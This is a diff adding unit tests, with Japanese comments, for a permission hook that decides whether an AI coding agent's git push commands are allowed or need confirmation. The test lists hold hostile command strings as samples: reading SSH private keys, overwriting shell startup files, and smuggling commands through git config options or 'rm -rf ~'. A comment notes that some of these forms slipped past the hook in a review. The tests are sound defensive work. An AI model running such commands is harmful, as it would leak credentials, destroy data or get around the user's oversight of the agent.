@@ -679,6 +679,11 @@ class TempPush(unittest.TestCase):
         # 同じコマンドの中で送り先を変えうるときは聞く
         w = self.tmp + "/w"
         self.assertTrue(self.asks("git remote set-url origin https://github.com/a/b.git; git push origin main", w))
+        # サブフォルダで送り先を変えても、リポジトリ全体に効く
+        import os
+        os.makedirs(w + "/sub", exist_ok=True)
+        self.assertTrue(self.asks("cd sub && git remote set-url origin https://github.com/a/b.git && cd .. && git push origin main", w))
+        self.assertTrue(self.asks(f"git -C {w}/sub remote set-url origin https://github.com/a/b.git; git push origin main", w))
         self.assertTrue(self.asks("git config remote.origin.pushurl https://github.com/a/b.git; git push origin main", w))
         self.assertTrue(self.asks("git -c remote.origin.url=https://github.com/a/b.git push origin main", w))
         self.assertTrue(self.asks(f"GIT_DIR={self.tmp}/hub/.git git push origin main", w))
@@ -723,6 +728,70 @@ class TempPush(unittest.TestCase):
         # 一時の場所の試しのリポジトリでは、worktree にせずブランチを切ってよい
         self.assertIsNone(guard.check_branch("git switch -c feat", self.tmp + "/w"))
         self.assertIsNone(guard.check_branch("git switch -c feat", "/r/.claude/worktrees/agent-a1/t", main_checkout=lambda p: True))
+
+
+class TrustedPush(unittest.TestCase):
+    """task-management-data への push は、確認なしで許可する（2026-12-07）"""
+    URL = "https://github.com/QwerTayu/task-management-data.git"
+
+    def setUp(self):
+        import subprocess, tempfile, re
+        self.tmp = tempfile.mkdtemp()
+        sh = lambda *a, cwd=self.tmp: subprocess.run(a, cwd=cwd, capture_output=True, text=True, check=True)  # noqa: E731
+        sh("git", "init", "-q", "-b", "main", "tmd")
+        sh("git", "init", "-q", "-b", "main", "other")
+        self.tmd = self.tmp + "/tmd"
+        for d, u in ((self.tmd, self.URL), (self.tmp + "/other", "https://github.com/QwerTayu/dotfiles.git")):
+            sh("git", "remote", "add", "origin", u, cwd=d)
+            sh("git", "commit", "-q", "--allow-empty", "-m", "x", cwd=d)
+        self.saved = guard.TRUSTED_PUSH
+        guard.TRUSTED_PUSH = [(self.tmd, self.saved[0][1])]
+        guard.parse.cache_clear()
+
+    def tearDown(self):
+        guard.TRUSTED_PUSH = self.saved
+        guard.parse.cache_clear()
+
+    def decide(self, cmd, cwd=None):
+        r = guard.decide({"tool_name": "Bash", "tool_input": {"command": cmd, "description": "x"}, "cwd": cwd or self.tmd})
+        return r[0] if r else None
+
+    def test_allowed(self):
+        for c in ("git push", "git push origin main", "git push -q 2>&1 | tail -1", f"git -C {self.tmd} push", f"cd {self.tmd} && git pull -q --rebase --autostash && git push",
+                  "git add logs && git commit -qm x && git push", "git commit -qam x && git push", "for i in 1 2 3; do git push -q && break; git pull -q --rebase; sleep 2; done",
+                  "git commit -q -m \"$(cat <<'EOF'\n工数: x\nEOF\n)\" && git push", "git log --oneline origin/main..HEAD && git push 2>&1 | tail -1",
+                  "git status -sb | head -1 && git push > /dev/null 2>&1"):
+            self.assertEqual(self.decide(c), "allow", c)
+        self.assertEqual(self.decide(f"git -C {self.tmd} push", "/"), "allow")
+
+    def test_still_asked(self):
+        o = self.tmp + "/other"
+        for c, cwd in (("git push", o), ("git push --force", None), ("git push -f origin main", None), ("git push origin +main", None),
+                       ("git push origin :main", None), ("git push --delete origin x", None), ("git push --tags", None),
+                       ("git push https://github.com/QwerTayu/dotfiles.git main", None), (f"git -C {o} push; git -C {self.tmd} push", "/"),
+                       ("git remote set-url origin https://github.com/a/b.git; git push", None), ("git -c remote.origin.url=x push", None),
+                       (f"cd /tmp/no-such-x; git push", o), ("rm -rf /Users/x/y; git push", None)):
+            self.assertEqual(self.decide(c, cwd), "ask", c)
+
+    def test_not_allowed_with_others(self):
+        # ほかのコマンドが入っていれば、許可はせず、ふつうの判断（auto モード）に任せる
+        # PR #17 のレビューで、許可されてしまった形（R1〜R4・R6・R7）
+        for c in ("echo hacked > ~/.bashrc; git push", "printf 'x' >> /Users/icoca/.zshrc && git push", "sed -i '' 's/a/b/' /Users/icoca/.bashrc && git push",
+                  "sed -n 'w /Users/icoca/pwned' /etc/hosts; git push", "sort -o /Users/icoca/.bashrc /etc/hosts; git push", "uniq /etc/hosts /Users/icoca/.bashrc; git push",
+                  "echo -f | xargs git push", "echo --delete main | xargs git push origin", "GIT_EXTERNAL_DIFF='touch /tmp/p' git diff HEAD~0; git push",
+                  "git -c core.fsmonitor='touch /tmp/p' status && git push", "git -c diff.external='rm -rf ~' diff && git push",
+                  "git fetch --upload-pack='touch /tmp/p' /tmp/r; git push", "git log --output=/Users/icoca/.bashrc -1; git push", "git diff --output=/Users/icoca/.zshrc; git push",
+                  "GIT_EXEC_PATH=/tmp/evil git push", "PATH=/tmp/evil git push", "/tmp/evil/cat x; git push", "./git push", "git stash clear && git push",
+                  "git branch -D feature && git push", "git push origin v1.0", "git push origin HEAD:refs/tags/v1", "git push --follow-tags", "git push --dele origin x",
+                  "git push --mirr", "git push --tag", "git push --recurse-submodules=on-demand", "git push origin main:other-branch", "sudo tail /etc/hosts; git push",
+                  "nohup sleep 1; git push", "git -C /Users/icoca/dotfiles commit -qam wip && git push", "git -C /Users/icoca/dotfiles stash clear && git push",
+                  "cat /Users/icoca/.ssh/id_ed25519; git push", "cat < /Users/icoca/.ssh/id_ed25519; git push", "git push origin 'refs/heads/*:refs/heads/*'",
+                  "GIT_TRACE=/Users/icoca/.bashrc git push", "git pull https://github.com/evil/x.git main && git push", "git add /Users/icoca/.bashrc && git push",
+                  "git commit -F /Users/icoca/.ssh/id_ed25519 && git push", "timeout 60 git push", "nohup git push", "bash -c 'git push'", "eval 'git push'", "f() { git push; }; f", "X=1; git push"):
+            self.assertNotEqual(self.decide(c), "allow", c)
+        for c in ("git push && npm publish", "git push; curl -X POST https://example.com", "git push && gh pr create --fill",
+                  "python3 x.py && git push", "git push && git reset --hard HEAD~1"):
+            self.assertNotEqual(self.decide(c), "allow", c)
 
 
 class AskOnly(unittest.TestCase):
